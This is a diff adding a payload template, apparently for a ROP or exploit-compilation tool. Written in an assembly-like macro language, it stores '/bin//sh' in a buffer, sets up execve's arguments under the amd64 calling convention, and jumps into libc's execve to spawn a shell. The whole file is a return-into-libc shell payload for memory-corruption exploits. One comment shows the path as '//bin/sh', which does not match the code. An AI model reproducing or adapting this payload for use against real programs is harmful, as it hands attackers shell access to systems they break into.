@@ -1,0 +1,30 @@
+; execve("/bin//sh", NULL, NULL) via a call into libc's execve()
+;
+;   int execve(const char *pathname, char *const argv[], char *const envp[]);
+;
+; Return-into-libc: glibc's execve is an ordinary C function (a thin wrapper
+; around the execve syscall, amd64 #59 / 0x3b), so we follow the SysV AMD64
+; convention -- arg1=rdi, arg2=rsi, arg3=rdx -- then transfer control to it.
+; argv=NULL and envp=NULL is the minimal invocation; Linux still accepts a NULL
+; argv (deprecated), so the new image gets no args/env. For a normal shell,
+; point rsi at an in-memory {&path, NULL} array instead.
+; execve returns only on error, so a plain `jmp` (no return slot) is enough.
+
+; '//bin/sh\0' setup: write the path string into a writable buffer
+lc(REG1)         ; REG1 <- "/bin//sh"   (8 bytes)
+lc(REG2)         ; REG2 <- &buf
+st(REG2, REG1)   ; [buf] <- "/bin//sh"
+free(REG1)
+free(REG2)
+lc(REG1)         ; REG1 <- 0            (NUL terminator qword)
+lc(REG2)         ; REG2 <- &buf+8
+st(REG2, REG1)   ; [buf+8] <- 0
+free(REG1)
+free(REG2)
+
+; execve(path, NULL, NULL)
+lc(rdi)          ; rdi <- &buf      path
+lc(rsi)          ; rsi <- 0         argv = NULL
+lc(rdx)          ; rdx <- 0         envp = NULL
+lc(rax)          ; rax <- &execve   libc symbol address
+raw([jmp], [rax], [], [rax, rdi, rsi, rdx])    ; jmp execve
